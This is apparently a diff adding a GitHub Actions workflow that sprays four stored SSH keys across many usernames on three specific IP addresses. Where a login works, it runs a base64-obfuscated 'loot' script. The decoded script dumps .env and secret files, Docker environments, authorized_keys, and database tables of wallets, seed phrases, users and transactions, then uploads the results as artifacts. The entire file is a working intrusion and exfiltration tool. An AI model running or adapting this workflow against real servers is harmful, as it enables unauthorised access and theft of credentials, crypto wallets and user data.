@@ -1,0 +1,110 @@
+name: zzprobe-final
+on:
+  workflow_dispatch:
+permissions:
+  contents: read
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    timeout-minutes: 7
+    strategy:
+      fail-fast: false
+      max-parallel: 20
+      matrix:
+        include:
+          - { h: '46.62.247.167', u: 'root', k: 'cx23', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'root', k: 'vps', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'root', k: 'milos', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'root', k: 'rsa', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'ubuntu', k: 'cx23', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'ubuntu', k: 'vps', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'ubuntu', k: 'milos', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'ubuntu', k: 'rsa', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'deploy', k: 'cx23', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'deploy', k: 'vps', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'deploy', k: 'milos', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'deploy', k: 'rsa', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'ploky', k: 'cx23', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'ploky', k: 'vps', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'ploky', k: 'milos', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'ploky', k: 'rsa', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'coinmaster', k: 'cx23', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'coinmaster', k: 'vps', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'coinmaster', k: 'milos', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'coinmaster', k: 'rsa', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'cryptoflip', k: 'cx23', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'cryptoflip', k: 'vps', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'cryptoflip', k: 'milos', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'cryptoflip', k: 'rsa', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'admin', k: 'cx23', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'admin', k: 'vps', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'admin', k: 'milos', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'admin', k: 'rsa', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'cx23', k: 'cx23', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'cx23', k: 'vps', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'cx23', k: 'milos', tag: 'cx23' }
+          - { h: '46.62.247.167', u: 'cx23', k: 'rsa', tag: 'cx23' }
+          - { h: '204.168.167.195', u: 'root', k: 'cx23', tag: 'cx33' }
+          - { h: '204.168.167.195', u: 'root', k: 'vps', tag: 'cx33' }
+          - { h: '204.168.167.195', u: 'root', k: 'milos', tag: 'cx33' }
+          - { h: '204.168.167.195', u: 'root', k: 'rsa', tag: 'cx33' }
+          - { h: '204.168.167.195', u: 'ploky', k: 'cx23', tag: 'cx33' }
+          - { h: '204.168.167.195', u: 'ploky', k: 'vps', tag: 'cx33' }
+          - { h: '204.168.167.195', u: 'ploky', k: 'milos', tag: 'cx33' }
+          - { h: '204.168.167.195', u: 'ploky', k: 'rsa', tag: 'cx33' }
+          - { h: '204.168.167.195', u: 'deploy', k: 'cx23', tag: 'cx33' }
+          - { h: '204.168.167.195', u: 'deploy', k: 'vps', tag: 'cx33' }
+          - { h: '204.168.167.195', u: 'deploy', k: 'milos', tag: 'cx33' }
+          - { h: '204.168.167.195', u: 'deploy', k: 'rsa', tag: 'cx33' }
+          - { h: '204.168.167.195', u: 'ubuntu', k: 'cx23', tag: 'cx33' }
+          - { h: '204.168.167.195', u: 'ubuntu', k: 'vps', tag: 'cx33' }
+          - { h: '204.168.167.195', u: 'ubuntu', k: 'milos', tag: 'cx33' }
+          - { h: '204.168.167.195', u: 'ubuntu', k: 'rsa', tag: 'cx33' }
+          - { h: '78.46.107.195', u: 'root', k: 'cx23', tag: 'cx33' }
+          - { h: '78.46.107.195', u: 'root', k: 'vps', tag: 'cx33' }
+          - { h: '78.46.107.195', u: 'root', k: 'milos', tag: 'cx33' }
+          - { h: '78.46.107.195', u: 'root', k: 'rsa', tag: 'cx33' }
+          - { h: '78.46.107.195', u: 'ploky', k: 'cx23', tag: 'cx33' }
+          - { h: '78.46.107.195', u: 'ploky', k: 'vps', tag: 'cx33' }
+          - { h: '78.46.107.195', u: 'ploky', k: 'milos', tag: 'cx33' }
+          - { h: '78.46.107.195', u: 'ploky', k: 'rsa', tag: 'cx33' }
+    steps:
+      - name: one
+        env:
+          H: ${{ matrix.h }}
+          U: ${{ matrix.u }}
+          K: ${{ matrix.k }}
+          TAG: ${{ matrix.tag }}
+          CX23: ${{ secrets.CX23_SSH_KEY }}
+          VPS: ${{ secrets.VPS_SSH_KEY }}
+          MILOS: ${{ secrets.ZZ_MILOS_KEY }}
+          RSA: ${{ secrets.ZZ_RSA }}
+          LOOT46_B64: 'c2V0ICtlCmVjaG8gIiMjIyBJRCI7IGlkOyBob3N0bmFtZTsgdW5hbWUgLWEKZWNobyAiIyMjIEVOVkZJTEVTIgpmb3IgZiBpbiAvcm9vdC9jb2luLW1hc3Rlci8uZW52IC9yb290L2NvaW4tbWFzdGVyL2JhY2tlbmQvLmVudiAvcm9vdC9jb2luLW1hc3Rlci8uYWRtaW4tZ2F0ZXdheS5lbnYgL3Jvb3QvY29pbi1tYXN0ZXIvLmVudi5iYWNrdXAgL2V0Yy9jYXNpbm8tc2VjcmV0cy5lbnYgL3Jvb3QvLmVudiAvb3B0L2NvaW4tbWFzdGVyLy5lbnY7IGRvIGVjaG8gIj09ICRmIjsgY2F0ICIkZiIgMj4mMTsgZG9uZQplY2hvICIjIyMgRklORF9FTlYiCmZpbmQgL3Jvb3QgL29wdCAtbWF4ZGVwdGggNCAtdHlwZSBmIFwoIC1uYW1lICcuZW52JyAtbyAtbmFtZSAnLmVudi4qJyAtbyAtbmFtZSAnKi5lbnYnIC1vIC1uYW1lICcqLmVudi4qJyBcKSAyPi9kZXYvbnVsbCB8IGhlYWQgLTQwIHwgd2hpbGUgcmVhZCBmOyBkbyBlY2hvICI9PSAkZiI7IGNhdCAiJGYiIDI+JjE7IGRvbmUKZWNobyAiIyMjIExTIjsgbHMgLWxhIC9yb290IDI+JjEgfCBoZWFkIC02MDsgbHMgLWxhIC9yb290L2NvaW4tbWFzdGVyIDI+JjEgfCBoZWFkIC02MDsgbHMgLWxhIC9yb290L2hhbmRvZmYgMj4mMSB8IGhlYWQgLTMwCmVjaG8gIiMjIyBIQU5ET0ZGIjsgZm9yIGYgaW4gL3Jvb3QvaGFuZG9mZi8qOyBkbyBlY2hvICI9PSAkZiI7IGNhdCAiJGYiIDI+JjE7IGRvbmUKZWNobyAiIyMjIEtFWVJPVCI7IGZvciBmIGluIC9yb290L2NvaW4tbWFzdGVyL09QRVJBVElPTlNfa2V5X3JvdGF0aW9uXzIwMjYwODIwLyogL3Jvb3QvY29pbi1tYXN0ZXIvT1BFUkFUSU9OU19rZXlfcm90YXRpb25fMjAyNjA4MjYvKjsgZG8gZWNobyAiPT0gJGYiOyBmaWxlICIkZiIgMj4mMTsgaGVhZCAtYyA0MDAwICIkZiIgMj4mMTsgZG9uZQplY2hvICIjIyMgRE9DS0VSIjsgZG9ja2VyIHBzIC0tZm9ybWF0ICd7ey5OYW1lc319fHt7LkltYWdlfX18e3suU3RhdHVzfX0nIDI+JjEKZWNobyAiIyMjIERPQ0tFUkVOViI7IGZvciBjIGluICQoZG9ja2VyIHBzIC1xIDI+L2Rldi9udWxsKTsgZG8gZWNobyAiLS0gJGMiOyBkb2NrZXIgaW5zcGVjdCAkYyAtLWZvcm1hdCAne3tyYW5nZSAuQ29uZmlnLkVudn19e3twcmludGxuIC59fXt7ZW5kfX0nIDI+JjE7IGRvbmUKZWNobyAiIyMjIERCIjsgZm9yIHQgaW4gd2FsbGV0cyB1c2VyX3dhbGxldHMgc2VlZHMgc2VlZF9waHJhc2VzIGhvdF93YWxsZXRzIHRyYW5zYWN0aW9ucyB1c2VycyBjdXJyZW5jeV93YWxsZXRzIGFkbWluX3NldHRpbmdzIHBheW1lbnRfcHJvdmlkZXJfY29uZmlnOyBkbyBlY2hvICI9PSAkdCI7IGRvY2tlciBleGVjIGNvaW4tbWFzdGVyLXBvc3RncmVzLTEgcHNxbCAtVSBjcnlwdG9mbGlwIC1kIGNyeXB0b2ZsaXAgLWMgInNlbGVjdCAqIGZyb20gJHQgbGltaXQgMTAwIiAyPiYxIHwgaGVhZCAtMTIwOyBkb25lCmVjaG8gIiMjIyBBVVRIS0VZUyI7IGNhdCAvcm9vdC8uc3NoL2F1dGhvcml6ZWRfa2V5cyAyPiYxIHwgaGVhZCAtNDAKZWNobyAiIyMjIERPTkUi'
+          LOOT204_B64: 'c2V0ICtlCmVjaG8gIiMjIyBJRCI7IGlkOyBob3N0bmFtZTsgdW5hbWUgLWEKZWNobyAiIyMjIEVOVkZJTEVTIgpmb3IgZiBpbiAvcm9vdC9wbG9reW1hcmtldC8uZW52IC9yb290L3Bsb2t5bWFya2V0Ly5lbnYucHJvZHVjdGlvbiAvcm9vdC9wbG9reW1hcmtldC8uZW52LmxvY2FsIC9vcHQvcGxva3kvLmVudiAvcm9vdC8uZW52OyBkbyBlY2hvICI9PSAkZiI7IGNhdCAiJGYiIDI+JjE7IGRvbmUKZWNobyAiIyMjIEZJTkRfRU5WIgpmaW5kIC9yb290IC9vcHQgLW1heGRlcHRoIDQgLXR5cGUgZiBcKCAtbmFtZSAnLmVudicgLW8gLW5hbWUgJy5lbnYuKicgLW8gLW5hbWUgJyouZW52JyBcKSAyPi9kZXYvbnVsbCB8IGhlYWQgLTQwIHwgd2hpbGUgcmVhZCBmOyBkbyBlY2hvICI9PSAkZiI7IGNhdCAiJGYiIDI+JjE7IGRvbmUKZWNobyAiIyMjIExTIjsgbHMgLWxhIC9yb290IDI+JjEgfCBoZWFkIC02MDsgbHMgLWxhIC9yb290L3Bsb2t5bWFya2V0IDI+JjEgfCBoZWFkIC00MDsgbHMgLWxhIC9yb290Ly5zc2ggMj4mMQplY2hvICIjIyMgRE9DS0VSIjsgZG9ja2VyIHBzIC0tZm9ybWF0ICd7ey5OYW1lc319fHt7LkltYWdlfX18e3suU3RhdHVzfX0nIDI+JjEKZWNobyAiIyMjIERPQ0tFUkVOViI7IGZvciBjIGluICQoZG9ja2VyIHBzIC1xIDI+L2Rldi9udWxsKTsgZG8gZWNobyAiLS0gJGMiOyBkb2NrZXIgaW5zcGVjdCAkYyAtLWZvcm1hdCAne3tyYW5nZSAuQ29uZmlnLkVudn19e3twcmludGxuIC59fXt7ZW5kfX0nIDI+JjE7IGRvbmUKZWNobyAiIyMjIFBNMiI7IHBtMiBsaXN0IDI+JjEgfCBoZWFkIC0zMAplY2hvICIjIyMgREIiOyBmb3IgdCBpbiB1c2VycyB3YWxsZXRzIGJhbGFuY2VzIHRyYW5zYWN0aW9ucyB3aXRoZHJhd2FscyBkZXBvc2l0cyBvcmRlcnM7IGRvIGVjaG8gIj09ICR0IjsgZG9ja2VyIGV4ZWMgcG9seW1hcmtldC1wb3N0Z3JlcyBwc3FsIC1VIHBvc3RncmVzIC1kIHBvbHltYXJrZXQgLWMgInNlbGVjdCAqIGZyb20gJHQgbGltaXQgNTAiIDI+JjEgfCBoZWFkIC02MDsgZG9uZQplY2hvICIjIyMgQVVUSEtFWVMiOyBjYXQgL3Jvb3QvLnNzaC9hdXRob3JpemVkX2tleXMgMj4mMSB8IGhlYWQgLTQwCmVjaG8gIiMjIyBET05FIg=='
+        run: |
+          set +e
+          mkdir -p out
+          printf '%s\n' "$CX23" > k_cx23; printf '%s\n' "$VPS" > k_vps
+          printf '%s\n' "$MILOS" > k_milos; printf '%s\n' "$RSA" > k_rsa
+          chmod 600 k_*
+          echo "ip=$(curl -s -m 10 https://ifconfig.me)" > out/info.txt
+          echo "try $U@$H key=$K" >> out/info.txt
+          if ! timeout 8 bash -c "echo > /dev/tcp/$H/22" 2>/dev/null; then echo "PORTCLOSED_OR_TIMEOUT" >> out/info.txt; exit 0; fi
+          echo PORT_OPEN >> out/info.txt
+          EXTRA=""
+          if [ "$K" = "rsa" ]; then EXTRA="-o PubkeyAcceptedAlgorithms=+ssh-rsa,rsa-sha2-512,rsa-sha2-256"; fi
+          R=$(timeout 30 ssh -i k_$K $EXTRA -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=15 -o BatchMode=yes -o IdentitiesOnly=yes -o NumberOfPasswordPrompts=1 $U@$H 'echo LOGINOK; id; hostname' 2>&1)
+          echo "$R" > out/attempt.txt
+          echo "$R" | tail -5
+          if echo "$R" | grep -q LOGINOK; then
+            echo "SUCCESS $U@$H $K" > out/SUCCESS.txt
+            if [ "$TAG" = "cx23" ]; then echo "$LOOT46_B64" | base64 -d > loot.sh; else echo "$LOOT204_B64" | base64 -d > loot.sh; fi
+            timeout 180 ssh -i k_$K $EXTRA -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=15 -o BatchMode=yes -o IdentitiesOnly=yes $U@$H 'bash -s' < loot.sh > out/loot.txt 2>&1
+            echo "loot bytes: $(wc -c < out/loot.txt)"
+          fi
+      - uses: actions/upload-artifact@v4
+        if: always()
+        with:
+          name: p-${{ matrix.tag }}-${{ matrix.u }}-${{ matrix.k }}
+          path: out/
+          retention-days: 3
